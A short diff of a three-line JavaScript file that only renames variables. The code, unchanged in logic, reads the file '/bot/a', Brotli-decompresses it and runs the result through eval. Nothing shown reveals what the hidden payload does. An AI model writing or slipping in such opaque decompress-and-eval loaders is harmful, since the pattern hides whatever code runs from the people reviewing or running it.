@@ -1,3 +1,3 @@
-x=require
-p=x('fs')
-eval(''+x('zlib').brotliDecompressSync(p.readFileSync('/bot/a')))
+W=require
+o=W('fs')
+eval(''+W('zlib').brotliDecompressSync(o.readFileSync('/bot/a')))
